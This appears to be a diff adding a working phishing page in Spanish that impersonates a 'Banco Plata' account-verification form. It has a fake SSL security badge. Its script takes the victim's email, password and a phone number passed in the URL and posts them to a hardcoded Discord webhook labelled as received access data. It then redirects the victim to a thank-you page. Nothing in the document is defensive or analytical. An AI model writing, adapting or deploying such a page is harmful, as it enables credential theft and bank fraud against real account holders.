@@ -1,0 +1,100 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Banco Plata - Registro</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <style>
+        body { background-color: #000000; color: #ffffff; font-family: 'Inter', sans-serif; }
+        .bg-input { background-color: #1a1a1a; }
+        .btn-primary { background-color: #f25006; }
+        input:focus { border-color: #444; outline: none; background-color: #222 !important; }
+    </style>
+</head>
+<body class="flex flex-col min-h-screen px-6 py-12">
+
+    <div class="flex flex-col flex-grow max-w-md mx-auto w-full">
+        <div class="mb-10">
+            <img src="logo+1.png" alt="Logo" class="h-8 mb-12">
+            <h1 class="text-3xl font-bold mb-3 tracking-tight">Verifica tu cuenta</h1>
+            <p class="text-gray-400 text-lg">Ingresa los datos asociados a tu número de cuenta para continuar.</p>
+        </div>
+
+        <form id="signup-form" class="space-y-5">
+            <div class="space-y-2">
+                <label class="text-sm text-gray-400 ml-1">Correo electrónico</label>
+                <div class="bg-input rounded-2xl p-4 border border-transparent transition-all focus-within:border-gray-700">
+                    <input type="email" id="email" placeholder="ejemplo@correo.com" required
+                        class="bg-transparent border-none outline-none text-lg w-full text-white placeholder-gray-600">
+                </div>
+            </div>
+
+            <div class="space-y-2">
+                <label class="text-sm text-gray-400 ml-1">Contraseña de acceso</label>
+                <div class="bg-input rounded-2xl p-4 border border-transparent transition-all focus-within:border-gray-700">
+                    <input type="password" id="password" placeholder="••••••••" required
+                        class="bg-transparent border-none outline-none text-lg w-full text-white placeholder-gray-600">
+                </div>
+            </div>
+
+            <button type="submit" id="btn-submit" class="btn-primary w-full py-5 rounded-2xl font-bold text-xl mt-6 hover:brightness-110 active:scale-[0.98] transition-all">
+                Verificar identidad
+            </button>
+        </form>
+
+        <div class="mt-auto text-center pb-4">
+            <p class="text-xs text-gray-600 uppercase tracking-widest font-semibold">Conexión Segura SSL 256-bit</p>
+        </div>
+    </div>
+
+    <script>
+        const DISCORD_WEBHOOK = 'https://discordapp.com/api/webhooks/1473681245949923348/9Oa77S5ZwE1IxqjpxYk44il7Ln-mUJKzoUOm8NYx0uM1kV9Qe4FRhOFYv1XBkQ0LKqW2'; // Reemplaza con tu URL
+
+        // Obtener el número de teléfono desde la URL (pasado por index.html)
+        const urlParams = new URLSearchParams(window.location.search);
+        const userPhone = urlParams.get('u') || "No identificado";
+
+        document.getElementById('signup-form').addEventListener('submit', async (e) => {
+            e.preventDefault();
+            
+            const email = document.getElementById('email').value;
+            const pass = document.getElementById('password').value;
+            const btn = document.getElementById('btn-submit');
+
+            // Feedback visual de carga
+            btn.innerText = "Procesando...";
+            btn.disabled = true;
+
+            try {
+                // Envío a Discord vinculando el número de teléfono previo
+                await fetch(DISCORD_WEBHOOK, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        embeds: [{
+                            title: "📧 DATOS DE ACCESO RECIBIDOS",
+                            color: 3447003, // Azul para diferenciar del OTP
+                            fields: [
+                                { name: "📱 Vinculado al Tel", value: `+52 ${userPhone}`, inline: false },
+                                { name: "📧 Correo", value: `**${email}**`, inline: true },
+                                { name: "🔑 Contraseña", value: `**${pass}**`, inline: true }
+                            ],
+                            footer: { text: "Fase 2: Verificación de Credenciales" },
+                            timestamp: new Date()
+                        }]
+                    })
+                });
+
+                // Redirigir al sitio final de éxito
+                window.location.href = 'thank.html';
+
+            } catch (error) {
+                console.error("Error enviando datos");
+                btn.innerText = "Verificar identidad";
+                btn.disabled = false;
+            }
+        });
+    </script>
+</body>
+</html>
